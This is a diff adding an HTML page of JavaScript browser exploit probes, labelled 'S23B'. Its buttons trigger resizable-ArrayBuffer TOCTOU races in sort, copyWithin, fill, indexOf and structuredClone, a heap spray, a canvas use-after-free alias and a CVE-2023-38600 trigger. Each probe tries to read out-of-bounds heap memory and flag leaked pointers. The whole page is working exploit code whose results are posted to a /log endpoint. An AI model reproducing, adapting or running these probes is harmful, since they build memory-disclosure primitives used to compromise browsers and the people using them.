@@ -1,0 +1,523 @@
+<!DOCTYPE html>
+<html>
+<head><meta charset="utf-8"><title>S23B</title></head>
+<body style="background:#111;color:#0f0;font-family:monospace;padding:10px">
+<h2>S23B: Uint32Array Sort OOB — bypass DAZ/FTZ</h2>
+<p style="color:#f00">DAZ/FTZ flush subnormal float64 to 0. Heap pointers ARE subnormals!</p>
+<p style="color:#ff0">Using Uint32Array instead of Float64Array to read raw bytes.</p>
+<button id="b1" onclick="testA()" style="font-size:22px;padding:10px 30px;background:#f00;color:#fff;border:none;margin:5px">A: Uint32 sort OOB</button>
+<button id="b2" onclick="testB()" style="font-size:22px;padding:10px 30px;background:#f80;color:#fff;border:none;margin:5px">B: Heap spray + sort</button>
+<button id="b3" onclick="testC()" style="font-size:22px;padding:10px 30px;background:#ff0;color:#000;border:none;margin:5px">C: BigUint64 sort</button>
+<button id="b4" onclick="testD()" style="font-size:22px;padding:10px 30px;background:#0f0;color:#000;border:none;margin:5px">D: Canvas UAF + Uint32</button>
+<button id="b5" onclick="testE()" style="font-size:22px;padding:10px 30px;background:#0ff;color:#000;border:none;margin:5px">E: GC + realloc</button>
+<button id="b6" onclick="testF()" style="font-size:22px;padding:10px 30px;background:#f0f;color:#fff;border:none;margin:5px">F: CVE-38600 copyWithin</button>
+<button id="b7" onclick="testG()" style="font-size:22px;padding:10px 30px;background:#888;color:#fff;border:none;margin:5px">G: structuredClone Uint32</button>
+<div id="s" style="font-size:11px;margin-top:10px;white-space:pre;max-height:65vh;overflow-y:auto"></div>
+<script>
+function L(s){
+  s=String(s).replace(/[\x00-\x1f]/g,function(c){return '\\x'+('0'+c.charCodeAt(0).toString(16)).slice(-2);});
+  try{var x=new XMLHttpRequest();x.open("POST","/log",false);x.setRequestHeader("Content-Type","application/json");x.send('{"msg":"'+s.replace(/[\\"]/g,function(c){return '\\'+c;})+'"}');}catch(e){}
+  document.getElementById("s").textContent+=s+"\n";
+}
+function hex32(v){return ("00000000"+(v>>>0).toString(16)).slice(-8);}
+
+// === A: Uint32Array sort TOCTOU — read OOB as raw uint32 ===
+function testA(){
+  L("=== S23B-A: Uint32Array sort OOB ===");
+
+  // Allocate RAB, fill ONLY first part, leave rest uninitialized
+  try{
+    var rab=new ArrayBuffer(400, {maxByteLength:400});
+    var ua=new Uint32Array(rab); // 100 elements
+
+    // Fill ONLY first 8 elements with marker
+    for(var i=0;i<8;i++) ua[i]=0xDEAD0000+i;
+    // DON'T fill rest — if RAB didn't zero-init, bytes 32-399 are heap data!
+
+    // Check elements 8-99 BEFORE sort
+    var preNonzero=0;
+    for(var i=8;i<100;i++){
+      if(ua[i]!==0){
+        preNonzero++;
+        if(preNonzero<=10) L("A: pre ua["+i+"]="+hex32(ua[i]));
+      }
+    }
+    L("A: pre-sort nonzero[8..99]="+preNonzero+"/92");
+
+    // Now sort with shrink
+    var shrunk=false;
+    var oobVals=[];
+    ua.sort(function(a,b){
+      if(!shrunk){
+        shrunk=true;
+        rab.resize(32); // shrink to 8 Uint32
+        L("A: shrunk to "+rab.byteLength);
+      }
+      // Capture ALL nonzero values seen by sort (these might be OOB)
+      if(a!==0) oobVals.push(a);
+      if(b!==0) oobVals.push(b);
+      return a-b;
+    });
+
+    L("A: sort done, oobVals="+oobVals.length);
+    // Dump unique nonzero OOB values
+    var seen={};
+    var unique=0;
+    for(var i=0;i<oobVals.length;i++){
+      var h=hex32(oobVals[i]);
+      if(!seen[h]){
+        seen[h]=true;
+        unique++;
+        if(unique<=30) L("A: oob="+h);
+      }
+    }
+    L("A: unique nonzero="+unique);
+
+    // Check for pointer-like values (high bits 0x00007f or similar)
+    for(var i=0;i<oobVals.length-1;i+=2){
+      var lo=oobVals[i], hi=oobVals[i+1];
+      // x86-64 user-space pointers: 0x00007f... or 0x000055...
+      if((hi>>>16)===0x7f || (hi>>>16)===0x55 || (hi>>>16)===0x56){
+        L("A: *** POINTER? lo="+hex32(lo)+" hi="+hex32(hi)+" ***");
+      }
+    }
+  }catch(e){L("A: "+e.message);}
+  L("=== S23B-A DONE ===");
+}
+
+// === B: Heap spray BEFORE RAB alloc, then sort OOB ===
+function testB(){
+  L("=== S23B-B: Heap spray + Uint32 sort ===");
+  try{
+    // Step 1: Create many objects to fill heap with pointers
+    var objects=[];
+    for(var i=0;i<200;i++){
+      var obj={
+        a: new ArrayBuffer(100),
+        b: document.createElement("div"),
+        c: [1,2,3,i],
+        d: "string"+i,
+        e: new Float64Array(10)
+      };
+      objects.push(obj);
+    }
+    L("B: sprayed 200 objects");
+
+    // Step 2: Free half of them to create holes
+    for(var i=0;i<200;i+=2){
+      objects[i]=null;
+    }
+    L("B: freed even objects");
+
+    // Step 3: Allocate RAB — might land in freed slot
+    var rab=new ArrayBuffer(400, {maxByteLength:400});
+    var ua=new Uint32Array(rab);
+
+    // Check if any elements are nonzero (leaked from freed objects)
+    var nonzero=0;
+    for(var i=0;i<100;i++){
+      if(ua[i]!==0){
+        nonzero++;
+        if(nonzero<=20) L("B: ua["+i+"]="+hex32(ua[i]));
+      }
+    }
+    L("B: initial nonzero="+nonzero+"/100");
+
+    // Step 4: Sort with shrink to read deeper OOB
+    for(var i=0;i<8;i++) ua[i]=8-i; // fill first 8 descending
+    var shrunk=false;
+    var oobPtrs=[];
+    ua.sort(function(a,b){
+      if(!shrunk){
+        shrunk=true;
+        rab.resize(32);
+      }
+      if(a!==0 && (a>>>16)!==0xDEAD){
+        oobPtrs.push(a);
+      }
+      return a-b;
+    });
+
+    L("B: oobPtrs="+oobPtrs.length);
+    for(var i=0;i<Math.min(oobPtrs.length,20);i++){
+      L("B: ptr="+hex32(oobPtrs[i]));
+    }
+
+    // Cleanup
+    objects=null;
+  }catch(e){L("B: "+e.message);}
+  L("=== S23B-B DONE ===");
+}
+
+// === C: BigUint64Array sort (if available) ===
+function testC(){
+  L("=== S23B-C: BigUint64Array sort ===");
+  try{
+    if(typeof BigUint64Array==="undefined"){
+      L("C: BigUint64Array NOT available");
+      L("=== S23B-C DONE ===");
+      return;
+    }
+    var rab=new ArrayBuffer(400, {maxByteLength:400});
+    var ba=new BigUint64Array(rab); // 50 elements
+
+    // Fill first 4 with markers
+    for(var i=0;i<4;i++) ba[i]=BigInt(4-i);
+
+    // Check rest
+    var preNz=0;
+    for(var i=4;i<50;i++){
+      if(ba[i]!==0n){
+        preNz++;
+        if(preNz<=5) L("C: pre ba["+i+"]=0x"+ba[i].toString(16));
+      }
+    }
+    L("C: pre nonzero[4..49]="+preNz+"/46");
+
+    var shrunk=false;
+    var oob64=[];
+    ba.sort(function(a,b){
+      if(!shrunk){
+        shrunk=true;
+        rab.resize(32); // 4 BigUint64
+      }
+      if(a!==0n) oob64.push(a);
+      return a<b?-1:a>b?1:0;
+    });
+
+    L("C: sort done, oob64="+oob64.length);
+    for(var i=0;i<Math.min(oob64.length,20);i++){
+      var v=oob64[i];
+      L("C: 0x"+v.toString(16));
+      // Check if pointer
+      var hi=Number(v>>32n);
+      if((hi&0xFFFF0000)===0x7f0000 || (hi&0xFFFF0000)===0x55000000){
+        L("C: *** POSSIBLE POINTER: 0x"+v.toString(16)+" ***");
+      }
+    }
+  }catch(e){L("C: "+e.message);}
+  L("=== S23B-C DONE ===");
+}
+
+// === D: Canvas UAF + read state as Uint32 ===
+function testD(){
+  L("=== S23B-D: Canvas UAF state read ===");
+  try{
+    // Set up UAF alias
+    var canvas=document.createElement("canvas");
+    canvas.width=64;canvas.height=64;
+    var dCtx=null;
+    var opts={};
+    Object.defineProperty(opts,"alpha",{get:function(){dCtx=canvas.getContext("2d");return true;}});
+    try{canvas.getContext("bitmaprenderer",opts);}catch(e){}
+    if(!dCtx){L("D: no UAF");L("=== S23B-D DONE ===");return;}
+
+    var sprayCtxs=[];var sprayCanvases=[];
+    for(var i=0;i<10;i++){
+      var c=document.createElement("canvas");c.width=64;c.height=64;
+      var ctx=c.getContext("2d");ctx.lineWidth=8800+i;
+      sprayCtxs.push(ctx);sprayCanvases.push(c);
+    }
+    var lw=dCtx.lineWidth;
+    if(lw<8800||lw>=8810){L("D: spray miss lw="+lw);L("=== S23B-D DONE ===");return;}
+    var idx=lw-8800;
+    var vCtx=sprayCtxs[idx];
+    L("D: alias OK, idx="+idx);
+
+    // Read various state through UAF and check for pointer-like values
+    // Key insight: some internal C++ state might be a pointer stored as bytes
+    // We'll read numeric fields and check their IEEE754 representation
+
+    // Read all numeric properties as float64
+    var numFields=["lineWidth","miterLimit","globalAlpha","shadowOffsetX","shadowOffsetY",
+                   "shadowBlur","lineDashOffset"];
+    for(var fi=0;fi<numFields.length;fi++){
+      var name=numFields[fi];
+      var val=dCtx[name];
+      // Convert float64 to two uint32
+      var buf=new ArrayBuffer(8);
+      new Float64Array(buf)[0]=val;
+      var u32=new Uint32Array(buf);
+      L("D: "+name+"="+val+" raw="+hex32(u32[1])+hex32(u32[0]));
+    }
+
+    // Try setting a known pointer-like pattern through vCtx and reading via dCtx
+    // The lineDash setter takes an array — internally stores a Vector<double>
+    // Set a lineDash pattern through vCtx
+    vCtx.setLineDash([1.0, 2.0, 3.0, 4.0, 5.0, 6.0, 7.0, 8.0]);
+    var ld=dCtx.getLineDash();
+    L("D: lineDash via UAF: len="+ld.length);
+    for(var i=0;i<ld.length;i++){
+      var buf2=new ArrayBuffer(8);
+      new Float64Array(buf2)[0]=ld[i];
+      var u322=new Uint32Array(buf2);
+      L("D: dash["+i+"]="+ld[i]+" raw="+hex32(u322[1])+hex32(u322[0]));
+    }
+
+    // Read string properties — they're JS strings wrapping C++ pointers
+    var strFields=["fillStyle","strokeStyle","font","textAlign","textBaseline",
+                   "direction","lineCap","lineJoin","globalCompositeOperation",
+                   "shadowColor","filter"];
+    for(var si=0;si<strFields.length;si++){
+      try{
+        var sv=dCtx[strFields[si]];
+        L("D: "+strFields[si]+"='"+sv+"'");
+      }catch(e){}
+    }
+
+    // getTransform returns DOMMatrix — read all 6 values
+    try{
+      var xf=dCtx.getTransform();
+      L("D: transform a="+xf.a+" b="+xf.b+" c="+xf.c+" d="+xf.d+" e="+xf.e+" f="+xf.f);
+      // Check raw bytes of transform
+      var xfArr=[xf.a,xf.b,xf.c,xf.d,xf.e,xf.f];
+      for(var xi=0;xi<xfArr.length;xi++){
+        var buf3=new ArrayBuffer(8);
+        new Float64Array(buf3)[0]=xfArr[xi];
+        var u323=new Uint32Array(buf3);
+        L("D: xf["+xi+"]="+xfArr[xi]+" raw="+hex32(u323[1])+hex32(u323[0]));
+      }
+    }catch(e){L("D: transform err: "+e.message);}
+
+    // Try getImageData at (0,0,1,1) through UAF — the ImageData object itself
+    try{
+      vCtx.fillStyle="#DEADBE";
+      vCtx.fillRect(0,0,1,1);
+      var imgd=dCtx.getImageData(0,0,4,4);
+      L("D: getImageData OK, len="+imgd.data.length);
+      // Dump first 64 bytes as uint32
+      var view32=new Uint32Array(imgd.data.buffer);
+      for(var i=0;i<Math.min(view32.length,16);i++){
+        L("D: px32["+i+"]="+hex32(view32[i]));
+      }
+    }catch(e){L("D: getImageData err: "+e.message);}
+  }catch(e){L("D: "+e.message);}
+  L("=== S23B-D DONE ===");
+}
+
+// === E: GC + RAB realloc — try to get uninitialized memory ===
+function testE(){
+  L("=== S23B-E: GC + RAB uninitialized ===");
+  try{
+    // Step 1: Allocate many small ArrayBuffers with known data
+    var bufs=[];
+    for(var i=0;i<500;i++){
+      var ab=new ArrayBuffer(400);
+      var v=new Uint32Array(ab);
+      v[0]=0xFACE0000+i;
+      v[1]=0xCAFE0000+i;
+      v[50]=0xBEEF0000+i;
+      v[99]=0xDEAD0000+i;
+      bufs.push(ab);
+    }
+    L("E: allocated 500 x 400-byte ArrayBuffers");
+
+    // Step 2: Free them all
+    bufs=null;
+    // No explicit GC — but allocate a lot to trigger it
+    var junk=[];
+    for(var i=0;i<1000;i++){
+      junk.push(new ArrayBuffer(200));
+    }
+    junk=null;
+    L("E: freed + GC pressure");
+
+    // Step 3: Allocate RAB in freed slot
+    var rab=new ArrayBuffer(400, {maxByteLength:400});
+    var ua=new Uint32Array(rab);
+
+    // Check if any slots contain our markers
+    var found=0;
+    for(var i=0;i<100;i++){
+      var v=ua[i];
+      if(v!==0){
+        found++;
+        if(found<=20) L("E: ua["+i+"]="+hex32(v));
+      }
+    }
+    L("E: nonzero="+found+"/100");
+
+    if(found===0){
+      L("E: RAB zero-initialized (expected by spec)");
+    }else{
+      L("E: *** RAB HAS STALE DATA! INFO LEAK! ***");
+    }
+  }catch(e){L("E: "+e.message);}
+  L("=== S23B-E DONE ===");
+}
+
+// === F: CVE-2023-38600 copyWithin + RAB resize TOCTOU ===
+function testF(){
+  L("=== S23B-F: CVE-2023-38600 copyWithin ===");
+  try{
+    // copyWithin(target, start_valueOf_shrinks, end)
+    // If unfixed: integer underflow in count calculation -> OOB memmove
+    var rab=new ArrayBuffer(0x1000, {maxByteLength:0x2000});
+    var ta=new Uint8Array(rab);
+    // Fill with markers
+    for(var i=0;i<ta.length;i++) ta[i]=(i&0xFF);
+
+    L("F: RAB byteLength="+rab.byteLength+" ta.length="+ta.length);
+
+    var triggered=false;
+    try{
+      ta.copyWithin(0x20, {valueOf:function(){
+        if(!triggered){
+          triggered=true;
+          rab.resize(0);
+          L("F: shrunk to 0 in valueOf!");
+        }
+        return 0;
+      }});
+      L("F: copyWithin completed OK (might be fixed)");
+    }catch(e){
+      L("F: copyWithin err: "+e.message);
+      L("F: err type: "+(e instanceof TypeError?"TypeError":e instanceof RangeError?"RangeError":"other"));
+    }
+
+    L("F: rab.byteLength="+rab.byteLength+" ta.length="+ta.length);
+
+    // Also test: fill with valueOf resize
+    rab.resize(0x1000);
+    var ta2=new Uint8Array(rab);
+    var triggered2=false;
+    try{
+      ta2.fill({valueOf:function(){
+        if(!triggered2){
+          triggered2=true;
+          rab.resize(0);
+          L("F: fill shrunk to 0!");
+        }
+        return 0x42;
+      }});
+      L("F: fill completed");
+    }catch(e){L("F: fill err: "+e.message);}
+
+    // Test: indexOf with valueOf resize
+    rab.resize(0x1000);
+    var ta3=new Uint32Array(rab);
+    var triggered3=false;
+    try{
+      var idx=ta3.indexOf({valueOf:function(){
+        if(!triggered3){
+          triggered3=true;
+          rab.resize(16);
+          L("F: indexOf shrunk to 16!");
+        }
+        return 0x42;
+      }});
+      L("F: indexOf result="+idx+" ta3.length="+ta3.length);
+    }catch(e){L("F: indexOf err: "+e.message);}
+
+    // Test: includes with valueOf resize
+    rab.resize(0x1000);
+    var ta4=new Uint32Array(rab);
+    for(var i=0;i<ta4.length;i++) ta4[i]=i;
+    var triggered4=false;
+    try{
+      var inc=ta4.includes({valueOf:function(){
+        if(!triggered4){
+          triggered4=true;
+          rab.resize(16);
+          L("F: includes shrunk to 16!");
+        }
+        return 100;
+      }});
+      L("F: includes result="+inc+" ta4.length="+ta4.length);
+    }catch(e){L("F: includes err: "+e.message);}
+
+    // Test: lastIndexOf with valueOf resize
+    rab.resize(0x1000);
+    var ta5=new Uint32Array(rab);
+    for(var i=0;i<ta5.length;i++) ta5[i]=i;
+    var triggered5=false;
+    try{
+      var lidx=ta5.lastIndexOf({valueOf:function(){
+        if(!triggered5){
+          triggered5=true;
+          rab.resize(16);
+          L("F: lastIndexOf shrunk to 16!");
+        }
+        return 100;
+      }});
+      L("F: lastIndexOf result="+lidx+" ta5.length="+ta5.length);
+    }catch(e){L("F: lastIndexOf err: "+e.message);}
+
+  }catch(e){L("F: "+e.message);}
+  L("=== S23B-F DONE ===");
+}
+
+// === G: structuredClone TOCTOU with Uint32Array ===
+function testG(){
+  L("=== S23B-F: structuredClone Uint32 ===");
+  try{
+    var rab=new ArrayBuffer(400, {maxByteLength:400});
+    var ua=new Uint32Array(rab);
+    for(var i=0;i<100;i++) ua[i]=0xAAAA0000+i;
+
+    // Clone captures pre-shrink state
+    var shrunk=false;
+    var evil={
+      get length(){
+        if(!shrunk){
+          shrunk=true;
+          rab.resize(16); // 4 Uint32 elements
+          L("F: shrunk during clone length access");
+        }
+        return 100;
+      }
+    };
+    for(var i=0;i<100;i++){
+      Object.defineProperty(evil, i, {
+        get:(function(idx){return function(){return ua[idx];};})(i),
+        enumerable:true
+      });
+    }
+
+    // structuredClone the RAB directly
+    try{
+      var clone=structuredClone(rab);
+      var cv=new Uint32Array(clone);
+      L("F: clone byteLength="+clone.byteLength);
+      var cloneNz=0;
+      for(var i=0;i<cv.length;i++){
+        if(cv[i]!==0){
+          cloneNz++;
+          if(cloneNz<=20) L("F: clone["+i+"]="+hex32(cv[i]));
+        }
+      }
+      L("F: clone nonzero="+cloneNz+"/"+cv.length);
+    }catch(e){L("F: clone err: "+e.message);}
+
+    // Clone AFTER shrink — does it use pre-shrink size?
+    rab.resize(400);
+    for(var i=0;i<100;i++) ua[i]=0xBBBB0000+i;
+    rab.resize(16);
+
+    try{
+      var clone2=structuredClone(rab);
+      var cv2=new Uint32Array(clone2);
+      L("F: clone2 byteLength="+clone2.byteLength+" (rab="+rab.byteLength+")");
+      for(var i=0;i<cv2.length;i++){
+        L("F: clone2["+i+"]="+hex32(cv2[i]));
+      }
+    }catch(e){L("F: clone2 err: "+e.message);}
+
+    // Clone TypedArray view after shrink
+    rab.resize(400);
+    for(var i=0;i<100;i++) ua[i]=0xCCCC0000+i;
+    rab.resize(16);
+
+    try{
+      var clone3=structuredClone(ua);
+      L("F: clone3 TypedArray length="+clone3.length);
+      for(var i=0;i<Math.min(clone3.length,20);i++){
+        L("F: clone3["+i+"]="+hex32(clone3[i]));
+      }
+    }catch(e){L("F: clone3 err: "+e.message);}
+  }catch(e){L("F: "+e.message);}
+  L("=== S23B-F DONE ===");
+}
+</script>
+</body>
+</html>
